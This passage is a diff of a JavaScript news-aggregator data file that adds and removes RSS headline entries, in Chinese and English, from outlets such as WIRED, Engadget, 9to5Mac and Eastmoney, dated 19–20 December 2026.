-     "pubDate": "Sat, 19 Dec 2026 21:00:00 +0800",
-     "summary": "过去几年，围绕鸿蒙生态的讨论，大多集中在两个问题上——有多少人在使用鸿蒙，又有多少应用完成了鸿蒙适配。放在鸿蒙独立发展之初，这两个问题几乎决定了一个新兴操作系统能否站稳脚跟。用户在意的是换一部手机之后 ...&lt;a href=&#34;https://sspai.com/post/121048&#34; target=&#34;_blank&#34;&gt;查看全文&lt;/a&gt;",
-     "source": "少数派"
-    },
-    {
-     "title": "“物流有数”上线：国家级物流平台先从“联接”做起",
-     "link": "https://www.tmtpost.com/8246746.html",
-     "pubDate": "Sat, 19 Dec 2026 20:56:41 +0800",
-     "summary": "12月19日，中国数联第二届科技创新暨生态伙伴大会在上海举行，主题是“数联物流网智汇产��链”，国家级物流大数据平台“物流有数”正式发布。",
-     "source": "钛媒体"
-    },
-    {
-     "title": "一名女性在冬天会进入类冬眠状态",
-     "link": "https://www.solidot.org/story?sid=86210",
-     "pubDate": "Sat, 19 Dec 2026 20:42:47 +0800",
-     "summary": "很多动物会在冬季冬眠，这种适应机制帮助它们在寒冷天气和食物匮乏的环境中生存下来。包括人类在内的灵长类动物通常不会冬眠。阿姆斯特丹大学医学中心 Chun-Xia Yi 副教授领导的团队报告了一个不同寻常的病例：一名女性会在冬季进入某种类冬眠综合征。每逢冬季她会反复出现体温过低和活动量减少。她的体温有时会降至 31 摄氏度。对大多数人而言，这会导致器官衰竭甚至死亡，但她却能反复恢复，且未留下任何并发症。她于 57 岁时因肺炎去世，肺炎与类冬眠综合征无关。尸检结果显示，患者下丘脑名为突触素（synaptophysin）的化学物质含量较低，冬眠动物也观察到类似的情况。研究团队正对她的基因组进行测序，以",
-     "source": "Solidot"
-    },
-    {
-     "title": "‘Dune: Part Three’ Review: Stunning Spectacle, Shallow Story",
-     "link": "https://www.wired.com/story/dune-part-three-review-plenty-of-vibes-and-not-much-else/",
-     "pubDate": "Sat, 19 Dec 2026 12:30:00 +0000",
-     "summary": "Denis Villeneuve’s final Dune movie is visually stunning, but both its characters and narrative lack the depth to make it truly epic.",
-     "source": "WIRED"
-    },
-    {
-     "title": "Trump aims to cement lax methane rules for oil and gas",
-     "link": "https://arstechnica.com/tech-policy/2026/12/trump-aims-to-cement-lax-methane-rules-for-oil-and-gas/",
-     "pubDate": "Sat, 19 Dec 2026 12:15:32 +0000",
-     "summary": "The administration hopes to end a long battle over emissions from oilfield infrastructure.",
-     "source": "Ars Technica"
-    },
-    {
-     "title": "Your Phone Now Comes With a Feature to Cure Your Motion Sickness",
-     "link": "https://www.wired.com/story/your-phone-now-comes-with-a-feature-to-cure-your-motion-sickness/",
-     "pubDate": "Sat, 19 Dec 2026 12:00:00 +0000",
-     "summary": "Start gaming, reading, and texting on the move while using these new features baked into Android and iOS.",
-     "source": "WIRED"
-    },
-    {
-     "title": "Best AT&amp;T Plan (2026): From Value to Elite",
-     "link": "https://www.wired.com/story/best-atandt-plan/",
-     "pubDate": "Sat, 19 Dec 2026 11:30:00 +0000",
-     "summary": "We explain all the options and highlight the best AT&amp;T plans for different folks.",
-     "source": "WIRED"
     }
    ]
   },
@@ -1636,53 +1678,88 @@ window.DATA = {
    "total": 7,
    "items": [
     {
+     "title": "You can mass-delete all of your iCloud emails in only a few clicks",
+     "link": "https://www.engadget.com/2345288/how-to-mass-delete-all-emails-icloud/",
+     "pubDate": "Sat, 19 Dec 2026 20:30:00 +0000",
+     "summary": "A cluttered inbox can eat into your iCloud storage fast. Here&#39;s how the Mail app on your iPhone or iPad can help you clean house in a few taps.",
+     "source": "Engadget"
+    },
+    {
+     "title": "Indie App Spotlight: ‘Health Stats’ gives you a years-end recap for Apple Health data",
+     "link": "https://9to5mac.com/2026/12/19/indie-app-spotlight-health-stats-gives-you-a-years-end-recap-for-apple-health-data/",
+     "pubDate": "Sat, 19 Dec 2026 20:30:00 +0000",
+     "summary": "Welcome to Indie App Spotlight. This is a weekly 9to5Mac series where we showcase the latest apps in the indie app world. If you’re a developer and would like your app featured, get in contact.\n\n\n\n\n\n\n\nAt the end of the year, Spotify Wrapped-style data recap features are all the rave. Health Stats gi",
+     "source": "9to5Mac"
+    },
+    {
+     "title": "You can measure your yard with Google Maps - here's how",
+     "link": "https://www.engadget.com/2345287/how-to-measure-yard-with-google-maps/",
+     "pubDate": "Sat, 19 Dec 2026 20:00:00 +0000",
+     "summary": "If you need to get an idea of the dimensions of a plot of land, Google Maps and Google Earth can get you reasonable estimates.",
+     "source": "Engadget"
+    },
+    {
+     "title": "What to do if your MacBook cursor keeps moving on its own",
+     "link": "https://www.engadget.com/2345279/what-do-macbook-cursor-moving-on-its-own/",
+     "pubDate": "Sat, 19 Dec 2026 19:45:00 +0000",
+     "summary": "A cursor moving on its own can be creepy. Thankfully, it&#39;s probably not a ghost taking over your MacBook. Here are some places and settings to check.",
+     "source": "Engadget"
+    },
+    {
+     "title": "You can build a working 3D printer almost entirely from Lego bricks",
+     "link": "https://www.engadget.com/2345277/lego-brick-3d-printer-diy-github-project/",
+     "pubDate": "Sat, 19 Dec 2026 19:30:00 +0000",
+     "summary": "University student Adam Turaj built a working 3D printer for under $200, using just $30 of Lego bricks for the frame. See how to build your own.",
+     "source": "Engadget"
+    },
+    {
+     "title": "6 Windows security settings you should check immediately",
+     "link": "https://www.engadget.com/2345276/windows-security-settings-you-should-check/",
+     "pubDate": "Sat, 19 Dec 2026 19:15:00 +0000",
+     "summary": "A quick security tune-up will make sure your system is protected against threats like hacking, malware and prying eyes.",
+     "source": "Engadget"
+    },
+    {
+     "title": "Deal: the Samsung Galaxy S26 Ultra is under $1,000 again",
+     "link": "https://www.gsmarena.com/deal_the_samsung_galaxy_s26_ultra_is_under_1000_again-news-75976.php",
+     "pubDate": "Sat, 19 Dec 2026 20:01:03 +0100",
+     "summary": "&lt;img src=&quot;https://fdn.gsmarena.com/imgroot/news/26/12/deals-us-samsung-galaxy-s26-ultra/-184x111/gsmarena_000.jpg&quot; width=&quot;184&quot; height=&quot;111&quot; hspace=&quot;3&quot; alt=&quot;&quot; border=&quot;0&quot; align=left style=\"background:#333333;padding:0px;margin:0px 4px 0px ",
+     "source": "GSMArena"
+    },
+    {
+     "title": "Why you should never buy a video doorbell without two-factor authentication",
+     "link": "https://www.engadget.com/2345271/why-never-buy-video-doorbell-without-two-factor-authentication/",
+     "pubDate": "Sat, 19 Dec 2026 19:00:00 +0000",
+     "summary": "It&#39;s a must for protecting your sensitive footage.",
+     "source": "Engadget"
+    },
+    {
+     "title": "Perplexity for Mac can now import your Codex and Claude Code setup",
+     "link": "https://9to5mac.com/2026/12/19/perplexity-for-mac-import-codex-claude-code/",
+     "pubDate": "Sat, 19 Dec 2026 17:55:45 +0000",
+     "summary": "Perplexity launched its own AI coding agent this week. If you already use OpenAI’s Codex or Anthropic’s Claude Code, Perplexity for Mac also now offers to import your projects, skills, and connectors.\n\n\n\n more…",
+     "source": "9to5Mac"
+    },
+    {
+     "title": "Grok Build can now run Xcode on a virtual Mac",
+     "link": "https://9to5mac.com/2026/12/19/grok-build-virtual-mac-iphone-apps/",
+     "pubDate": "Sat, 19 Dec 2026 17:00:55 +0000",
+     "summary": "Grok Build now gives its AI coding agents their own virtual Macs to build and test iPhone apps. You can even take over the Mac and try the app yourself.\n\n\n\n more…",
+     "source": "9to5Mac"
+    },
+    {
+     "title": "Here’s how I’m keeping the new macOS 27.3 menu bar indicator hidden",
+     "link": "https://9to5mac.com/2026/12/19/hide-macos-27-3-menu-bar-indicator-disbar/",
+     "pubDate": "Sat, 19 Dec 2026 16:30:57 +0000",
+     "summary": "During the macOS 27.3 beta cycle, I shared two Terminal workarounds for hiding the new menu bar indicator. Unfortunately, neither survived Monday’s macOS 27.3 release.\n\n\n\nThe good news is that a free Mac app called Disbar has proved reliable. So far, the indicator has stayed hidden, and the latest u",
+     "source": "9to5Mac"
+    },
+    {
      "title": "Redmi Turbo 6 Max may not be called that after all",
      "link": "https://www.gsmarena.com/redmi_turbo_6_max_may_not_be_called_that_after_all-news-75989.php",
      "pubDate": "Sat, 19 Dec 2026 17:09:02 +0100",
      "summary": "&lt;img src=&quot;https://fdn.gsmarena.com/imgroot/news/26/12/redmi-turbo-6-max-name/-184x111/gsmarena_000.jpg&quot; width=&quot;184&quot; height=&quot;111&quot; hspace=&quot;3&quot; alt=&quot;&quot; border=&quot;0&quot; align=left style=\"background:#333333;padding:0px;margin:0px 4px 0px 0px;border-",
      "source": "GSMArena"
-    },
-    {
-     "title": "iOS 27 added a feature that might save your relationship",
-     "link": "https://www.engadget.com/2345229/ios-27-added-call-context-feature-save-your-relationship/",
-     "pubDate": "Sat, 19 Dec 2026 16:00:00 +0000",
-     "summary": "Call Context can add another layer of info when you place calls.",
-     "source": "Engadget"
-    },
-    {
-     "title": "How much power does a PlayStation 5 actually use?",
-     "link": "https://www.engadget.com/2345225/how-much-power-playstation-5-uses/",
-     "pubDate": "Sat, 19 Dec 2026 15:45:00 +0000",
-     "summary": "Wondering if your PlayStation 5 is behind your higher power bill? Here&#39;s what the console really uses and what it could mean for your wallet.",
-     "source": "Engadget"
-    },
-    {
-     "title": "Why new electric toothbrushes now include Bluetooth",
-     "link": "https://www.engadget.com/2345221/why-new-electric-toothbrush-include-bluetooth/",
-     "pubDate": "Sat, 19 Dec 2026 15:30:00 +0000",
-     "summary": "Bluetooth electric toothbrushes promise better brushing through a companion app. Here&#39;s what the feature adds and who might want to pay for it.",
-     "source": "Engadget"
-    },
-    {
-     "title": "Tesla may restrict Supercharger access for drivers who skip the virtual queue",
-     "link": "https://www.engadget.com/2351392/tesla-restricts-supercharger-access-drivers-who-skip-virual-queue/",
-     "pubDate": "Sat, 19 Dec 2026 15:15:00 +0000",
-     "summary": "Tesla is warning drivers that their access to busy Supercharger sites could be cut off if they repeatedly jump queues.",
-     "source": "Engadget"
-    },
-    {
-     "title": "These 5 settings can make your monitor easier on the eyes",
-     "link": "https://www.engadget.com/2346882/best-monitor-settings-for-eye-strain/",
-     "pubDate": "Sat, 19 Dec 2026 15:15:00 +0000",
-     "summary": "Eye strain isn&#39;t inevitable if you have to use a computer all day. Changing your habits and a few settings can help make the experience more comfortable.",
-     "source": "Engadget"
-    },
-    {
-     "title": "How much would it cost to replace an out-of-warranty iPhone battery?",
-     "link": "https://www.engadget.com/2345216/how-much-would-it-cost-replace-iphone-battery-out-of-warranty/",
-     "pubDate": "Sat, 19 Dec 2026 15:00:00 +0000",
-     "summary": "Every iPhone battery fails eventually, and when that time comes, you&#39;d best be ready to pay for a replacement. How much that&#39;ll cost depends on several factors.",
-     "source": "Engadget"
     },
     {
      "title": "Apple @ Work: Exhibitly turns iPhone text messages into court-ready PDFs on your Mac",
@@ -1762,46 +1839,11 @@ window.DATA = {
      "source": "GSMArena"
     },
     {
-     "title": "Just saw Avengers: Doomsday? Here’s how to read Secret Wars on iPhone and iPad",
-     "link": "https://9to5mac.com/2026/12/18/avengers-doomsday-read-secret-wars-iphone-ipad/",
-     "pubDate": "Sat, 19 Dec 2026 04:00:00 +0000",
-     "summary": "If you’ve seen Avengers: Doomsday and want to get into the comics, Marvel’s 2015 Secret Wars series is a good place to start. You can read all nine issues on iPhone and iPad, and your library card may let you read them for free.\n\n\n\n more…",
-     "source": "9to5Mac"
-    },
-    {
-     "title": "Honor confirms key details about the upcoming Tablet X10 Note",
-     "link": "https://www.gsmarena.com/honor_confirms_key_details_about_the_upcoming_tablet_x10_note-news-75981.php",
-     "pubDate": "Sat, 19 Dec 2026 03:03:02 +0100",
-     "summary": "&lt;img src=&quot;https://fdn.gsmarena.com/imgroot/news/26/12/honor-x10-note-teaser/-184x111/gsmarena_000.jpg&quot; width=&quot;184&quot; height=&quot;111&quot; hspace=&quot;3&quot; alt=&quot;&quot; border=&quot;0&quot; align=left style=\"background:#333333;padding:0px;margin:0px 4px 0px 0px;border-s",
-     "source": "GSMArena"
-    },
-    {
-     "title": "Apple cites OpenAI’s own defense against xAI in bid to dismiss countersuit",
-     "link": "https://9to5mac.com/2026/12/18/apple-cites-openais-own-defense-against-xai-in-bid-to-dismiss-countersuit/",
-     "pubDate": "Sat, 19 Dec 2026 01:54:37 +0000",
-     "summary": "Apple has filed a motion to dismiss OpenAI’s counterclaims of trade secret theft and unfair competition in the lawsuit it brought against the ChatGPT maker earlier this year. Here are the details.\n\n\n\n more…",
-     "source": "9to5Mac"
-    },
-    {
-     "title": "9to5Mac Daily: December 18, 2026 – iPhone 18 details, Apple Sports update",
-     "link": "https://9to5mac.com/2026/12/18/daily-december-18-2026/",
-     "pubDate": "Fri, 18 Dec 2026 23:46:40 +0000",
-     "summary": "Listen to a recap of the top stories of the day from 9to5Mac. 9to5Mac Daily is available on iTunes and Apple’s Podcasts app, Stitcher, TuneIn, Google Play, or through our dedicated RSS feed for Overcast and other podcast players.\n\n\n\nSponsored by Lexar: Meet Lexar Muse, the world’s thinnest portable ",
-     "source": "9to5Mac"
-    },
-    {
      "title": "How to enable the Gemini app&#8217;s deeper Google Messages integration on Android",
      "link": "https://9to5google.com/2026/12/18/gemini-integration-google-messages-android/",
      "pubDate": "Fri, 18 Dec 2026 23:41:00 +0000",
      "summary": "As previewed with the Gemini agent announcement earlier this week, Google is rolling out a deeper integration for Google Messages on Android.\n\n\n\n more…",
      "source": "9to5Google"
-    },
-    {
-     "title": "Apple News+ puzzles are now available in more countries",
-     "link": "https://9to5mac.com/2026/12/18/apple-news-puzzles-are-now-available-in-more-countries/",
-     "pubDate": "Fri, 18 Dec 2026 22:42:00 +0000",
-     "summary": "Among the many new features Apple introduced with this Monday’s release of iOS 27.3 and its counterparts is an expansion of its Apple News+ puzzle collection, which had previously been limited to the US and English-speaking Canada. Here are the details.\n\n\n\n more…",
-     "source": "9to5Mac"
     },
     {
      "title": "OnePlus 16R may be how the rest of the world meets China’s OnePlus Turbo 7 Pro",
@@ -1854,6 +1896,55 @@ window.DATA = {
    "total": 13,
    "items": [
     {
+     "title": "美法官要求退还“非法”进口关税 或超300亿美元",
+     "link": "https://finance.eastmoney.com/news/1352,202612193959787568.html",
+     "pubDate": "Sun, 20 Dec 2026 04:23:30 +0800",
+     "summary": "　　或超300亿美元，美法官要求退还　　美国国际贸易法院一名法官18日就一项涉及关税退款的集体诉讼案作出裁决，要求美国国土安全部下属海关与边境保护局在限定时间内向该案涉及的进口商退还今年初被裁定非法的进口关税。该诉讼涉及的退款金额可能超过300亿美元。　　根据裁决，在裁决发布60天内，联邦政府应更新电子退款系统，并在此后30天内通过法院发布接收退款申请的公告。　　裁决指出，该集体诉讼包括所有未单独提起退款诉讼但已支付《国际紧急经济权力法》关税的进口商。不过，本裁决不涉及小额包裹免税待遇问题。　　法官表示，联邦政府可能就本案提起上诉并要求暂停执行裁决，但国际贸易法院倾向于不同意暂停执行。　　加利",
+     "source": "东方财富股票"
+    },
+    {
+     "title": "光伏组件退役潮来了 回收产业爆发",
+     "link": "https://finance.eastmoney.com/news/1355,202612193959789758.html",
+     "pubDate": "Sun, 20 Dec 2026 04:10:49 +0800",
+     "summary": "　　据中国光伏行业协会预计，2030年后国内光伏组件废弃量将迎来高峰，年废弃量约140万吨。近年来，部分光伏组件已经到达退役年限，技术升级也带来了大批量的组件换新，组件“退役潮”正加速到来。　　在江苏常州一家光伏组件回收企业，记者注意到，退役光伏组件已经基本堆满了仓库。企业负责人告诉记者，今年光伏组件退役量增长较快，企业也加紧在周边地区收货，目前仓库的库存能满足3个月以上的产能消耗。　　据了解，前几年光伏退役组件量少价低，不具备规模效应，运输成本有时甚至比组件的成本还要高。今年银、铜等金属价格在高位震荡，回收效益有所提高，企业也在提高有价资源的回收率。　　业内人士判断，光伏组件回收是光伏全产业",
+     "source": "东方财富股票"
+    },
+    {
+     "title": "法国总统安全组车辆涉嫌撞死行人",
+     "link": "https://finance.eastmoney.com/news/1351,202612203959793158.html",
+     "pubDate": "Sun, 20 Dec 2026 03:30:44 +0800",
+     "summary": "　　据法国方面19日消息，一辆载有两名法国总统安全组成员的公务车当地时间18日晚涉嫌在巴黎以西的伊夫林省撞倒一名行人，致其死亡。该省检方已就此展开调查。（文章来源：央视新闻客户端）",
+     "source": "东方财富股票"
+    },
+    {
+     "title": "中外专家共议具身智能落地“最后一公里”",
+     "link": "https://finance.eastmoney.com/news/1355,202612193959788655.html",
+     "pubDate": "Sun, 20 Dec 2026 03:10:08 +0800",
+     "summary": "　　“2026北京人形全球生态伙伴大会暨品牌焕新发布”19日在北京举行，中外专家与产业人士围绕具身智能从实验室、赛场走向真实场景的“最后一公里”展开对话。与会专家判断，具身智能模型泛化能力有望在2027年大幅提升，真实场景中的可靠性是落地关键。　　2024年图灵奖得主理查德·萨顿(Richard Sutton)在视频致辞中表示，中国在机器人硬件创新和大规模制造方面是全球领导者。北京相关生态系统正蓬勃兴起，涌现出许多令人兴奋的项目，如世界人形机器人运动会展示了机器人惊人的速度和敏捷性。 8月26日，第二届世界人形机器人运动会100米决赛在北京国家速滑馆举行。在100米大型组的比赛中，来自天骄队的",
+     "source": "东方财富股票"
+    },
+    {
+     "title": "儿童手表该做加法还是减法 《儿童手表安全技术要求》明年落地 AI功能受监管",
+     "link": "https://hk.eastmoney.com/news/11362,202612203959791848.html",
+     "pubDate": "Sun, 20 Dec 2026 02:50:07 +0800",
+     "summary": "　　从打电话、定位，到接入大模型、陪聊教题，儿童手表正衍生出越来越多AI功能。小天才、米兔、华为等品牌，纷纷把AI写进手表的功能菜单。功能越堆越多，家长的分歧也越来越大：有人觉得AI实用，有人则担心孩子沉迷。“不给孩子手机，现在倒好，天天捧着手表玩。”　　明年1月1日，首部儿童手表强制性国家标准《儿童手表安全技术要求》和新修订的《广东省未成年人保护条例》将同日实施。一国标、一条例共同释放信号：AI功能不是想加就加，手表的安全底线与课堂边界正在被重新划定。　　市场　　越来越多儿童手表加入“AI功能”　　如今，AI能力已不再是电脑和手机的专属，越来越多儿童手表也加入各色AI功能。今年5月上市的小天",
+     "source": "东方财富股票"
+    },
+    {
+     "title": "俄副外长：俄愿在条件成熟时参加下轮俄美乌三方谈判",
+     "link": "https://finance.eastmoney.com/news/1351,202612203959793022.html",
+     "pubDate": "Sun, 20 Dec 2026 02:30:38 +0800",
+     "summary": "　　当地时间12月19日，俄罗斯外交部官网刊登副外长加卢津接受专访的文章。加卢津表示，俄方愿意在条件成熟时参加下一轮乌克兰问题俄美乌三方谈判。他表示，此类会晤已取得实际成效，尤其是在人道主义方面，但现在讨论会谈时间和地点还为时尚早。　　加卢津表示，此前俄美乌三方谈判时，欧洲方面以各种借口试图插手，但未能提出任何建设性建议。加卢津表示，俄方并未拒绝与欧洲对话，也未对整个欧洲关闭大门。　　俄副外长：若立陶宛关闭边境俄将立即作出反应　　在回答有关俄罗斯与白俄罗斯如何评估立陶宛关闭边境的可能性、加里宁格勒过境运输是否面临现实威胁的相关提问时，加卢津表示，俄方密切关注立��宛旨在通过阻碍正常货运和客运流",
+     "source": "东方财富股票"
+    },
+    {
+     "title": "Real estate stocks rise alongside broader markets; 2027 may hold positive surprises",
+     "link": "https://seekingalpha.com/news/4684761-real-estate-stocks-rise-alongside-broader-markets-2027-may-hold-positive-surprises?utm_source=feed_news_all&amp;utm_medium=referral&amp;feed_item_type=news",
+     "pubDate": "Sat, 19 Dec 2026 12:00:32 -0500",
+     "summary": "",
+     "source": "Seeking Alpha"
+    },
+    {
      "title": "Hims &amp; Hers adds Novo's Glemway as new weight loss option",
      "link": "https://seekingalpha.com/news/4684847-hims-and-hers-adds-novo-glemway-new-weight-loss-option?utm_source=feed_news_all&amp;utm_medium=referral&amp;feed_item_type=news",
      "pubDate": "Sat, 19 Dec 2026 11:07:54 -0500",
@@ -1882,58 +1973,9 @@ window.DATA = {
      "source": "Seeking Alpha"
     },
     {
-     "title": "中国建成世界最大规模强流质子超导直线加速器",
-     "link": "https://finance.eastmoney.com/news/1353,202612193959790092.html",
-     "pubDate": "Sat, 19 Dec 2026 23:30:43 +0800",
-     "summary": "　　记者19日从中国科学院近代物理研究所获悉，由该所承担建设的国家重大科技基础设施——加速器驱动嬗变研究装置(CiADS)近日迎来里程碑节点，其超导直线加速器顺利实现4K液氦低温下真空全线贯通，标志着世界上最大规模的强流质子超导直线加速器建成。　　CiADS超导直线加速器本次全线真空贯通，加速器所有超导加速单元、束流管道、配套泵组与测量设备完成精准对接，整体达到超高真空低温运行指标，是中国在大型超导加速器研制领域自主创新的又一标志性成果。 　　图为CiADS超导直线加速器隧道。(中国科学院近代物理研究所供图)　　中国科学院近代物理研究所介绍，该所直线加速器团队持续推进超导加速器行业标准化技术体",
-     "source": "东方财富股票"
-    },
-    {
      "title": "FAA looking at greater AI role for air traffic control: report",
      "link": "https://seekingalpha.com/news/4684844-faa-looking-greater-ai-role-air-traffic-control?utm_source=feed_news_all&amp;utm_medium=referral&amp;feed_item_type=news",
      "pubDate": "Sat, 19 Dec 2026 10:26:23 -0500",
-     "summary": "",
-     "source": "Seeking Alpha"
-    },
-    {
-     "title": "宇通客车拟6.82亿元购买宇通商用车100%股权，拓展新能源重轻卡市场",
-     "link": "https://finance.eastmoney.com/news/11219,202612193959790180.html",
-     "pubDate": "Sat, 19 Dec 2026 23:20:16 +0800",
-     "summary": "　　12月19日，宇通客车公告（600066.SH）称，拟以自有资金 6.82 亿元购买控股股东宇通集团所持宇通商用车100% 股权。本次交易构成关联交易，不构成重大资产重组，无须提交股东会审议。完成交割后，宇通商用车将成为宇通客车全资子公司并纳入合并报表。　　据悉，宇通商用车主营新能源重卡、新能源轻卡产品的研发、制造与销售，在该领域已形成一定的技术积累和市场基础；其子公司业务涵盖电池、电机、电控、充电桩等新能源关键零部件，与公司在新能源商用车产业链上高度互补。　　近年来，宇通商用车整体经营稳健。2025年实现营收64.78亿元，净利润1.89亿元。2026年前三季度实现营收37.04亿元，净",
-     "source": "东方财富股票"
-    },
-    {
-     "title": "最高检严打骗保与欠薪：前三季度3200余人涉医保骗保被诉，帮助超1.2万人追回欠薪1.5亿余元",
-     "link": "https://finance.eastmoney.com/news/11790,202612193959789935.html",
-     "pubDate": "Sat, 19 Dec 2026 23:14:05 +0800",
-     "summary": "　　据央视新闻12月19日从最高人民检察院获悉，2026年1月至9月，全国检察机关共批准逮捕医保骗保犯罪1300余人，起诉3200余人，推动形成“不敢骗”的高压态势。　　据介绍，今年以来，全国检察机关聚焦重点人群保护、医疗保障、个人信息安全、劳动者权益保障等重点领域，统筹推进“检护民生”工作。1月至9月，全国检察机关共起诉被害人为老年人的犯罪4.3万余人、被害人为残疾人的犯罪3100余人；共批准逮捕侵犯公民个人信息犯罪2100余人、起诉4200余人，全力维护公民个人信息权益。　　检察机关对侵害未成年人犯罪保持“零容忍”，2026年1月至9月，全国检察机关起诉侵害未成年人犯罪5.2万人，监督立案",
-     "source": "东方财富股票"
-    },
-    {
-     "title": "美就驻韩美军费用向韩“开价”美韩还能否“兄弟同心”？",
-     "link": "https://finance.eastmoney.com/news/1351,202612193959789619.html",
-     "pubDate": "Sat, 19 Dec 2026 23:10:42 +0800",
-     "summary": "　　当地时间12月18日，美国总统特朗普在佛罗里达州海湖庄园会见韩国总统李在明。　　特朗普在回答记者相关提问时表示，美韩正在就美军驻扎问题进行讨论，他暗示韩国应当承担更多驻韩美军费用。他表示，双方力争达成协议，既让美军继续驻扎在韩国，又能让各方都满意。　　特朗普暗示韩国应承担更多驻韩美军费用，体现了美国政府怎样的外交思路与立场？　　除军费分摊外，美韩在经济、安全领域摩擦不断，美韩关系因何生出嫌隙？　　未来美韩同盟还能否 “兄弟同心”？　　总台环球资讯《闪评》专访中国国际问题研究院世界经济与发展研究所所长王瑞彬带来详细解读：　　美暗示韩承担更多驻韩美军费用　　据外媒报道，特朗普在同李在明的会见中",
-     "source": "东方财富股票"
-    },
-    {
-     "title": "联域股份：公司植物照明业务快速放量 后续有望延续较好增长态势",
-     "link": "https://finance.eastmoney.com/news/11219,202612193959789579.html",
-     "pubDate": "Sat, 19 Dec 2026 23:03:00 +0800",
-     "summary": "　　人民财讯12月19日电，联域股份近日接受机构调研时表示，受益于海外设施农业扩容、温室与垂直农场持续建设，叠加存量种植设施高能效LED灯具更新改造需求释放，公司植物照明业务快速放量，后续有望延续较好增长态势。（文章来源：证券时报网）",
-     "source": "东方财富股票"
-    },
-    {
-     "title": "光伏组件退役潮来了！回收产业爆发",
-     "link": "https://finance.eastmoney.com/news/1355,202612193959789758.html",
-     "pubDate": "Sat, 19 Dec 2026 23:02:49 +0800",
-     "summary": "　　据中国光伏行业协会预计，2030年后国内光伏组件废弃量将迎来高峰，年废弃量约140万吨。近年来，部分光伏组件已经到达退役年限，技术升级也带来了大批量的组件换新，组件“退役潮”正加速到来。　　在江苏常州一家光伏组件回收企业，记者注意到，退役光伏组件已经基本堆满了仓库。企业负责人告诉记者，今年光伏组件退役量增长较快，企业也加紧在周边地区收货，目前仓库的库存能满足3个月以上的产能消耗。　　据了解，前几年光伏退役组件量少价低，不具备规模效应，运输成本有时甚至比组件的成本还要高。今年银、铜等金属价格在高位震荡，回收效益有所提高，企业也在提高有价资源的回收率。　　业内人士判断，光伏组件回收是光伏全产业",
-     "source": "东方财富股票"
-    },
-    {
-     "title": "Largecap banks, Robinhood, Principal Financial lead gainers: week's financials wrap",
-     "link": "https://seekingalpha.com/news/4684734-largecap-banks-robinhood-principal-financial-lead-gainers-weeks-financials-wrap?utm_source=feed_news_all&amp;utm_medium=referral&amp;feed_item_type=news",
-     "pubDate": "Sat, 19 Dec 2026 10:00:13 -0500",
      "summary": "",
      "source": "Seeking Alpha"
     },
@@ -1990,7 +2032,7 @@ window.DATA = {
      "title": "谁能决定美国AI基建的成败？高盛点名数据中心建设关键州",
      "link": "https://wallstreetcn.com/articles/3788496",
      "pubDate": "Sat, 19 Dec 2026 19:48:35 +0800",
-     "summary": "美国数据中心扩张的真正瓶颈，正从电网和设备转向州议会的会期日程。\n高盛Carly Davenport团队在最新研报中，按2027年各州会期排出时间表：全球最大数据中心市场弗吉尼亚会期仅45天，2月27日休会；第二大市场得州两年才开一次会，5月31日前谈不拢，就要等到2029年。\n高盛同时给出一个比市场更平静的判断。得州、佐治亚、俄亥俄虽在11月选出民主党州长，但议会分裂，永久暂停数据中心开发更难通过，更可能落地的是一组针对性细则：谁为新基础设施付费、用户账单、用水、选址与社区影响，以及大概率终结州级税收优惠。\n市场影响集中在2028和2029年。弗吉尼亚与得州分别占��来两年美国数据中心需求增",
+     "summary": "美国数据中心扩张的真正瓶颈，正从电网和设备转向州议会的会期日程。\n高盛Carly Davenport团队在最新研报中，按2027年各州会期排出时间表：全球最大数据中心市场弗吉尼亚会期仅45天，2月27日休会；第二大市场得州两年才开一次会，5月31日前谈不拢，就要等到2029年。\n高盛同时给出一个比市场更平静的判断。得州、佐治亚、俄亥俄虽在11月选出民主党州长，但议会分裂，永久暂停数据中心开发更难通过，更可能落地的是一组针对性细则：谁为新基础设施付费、用户账单、用水、选址与社区影响，以及大概率终结州级税收优惠。\n市场影响集中在2028和2029年。弗吉尼亚与得州分别占未来两年美国数据中心需求增量",
      "source": "华尔街见闻"
     },
     {
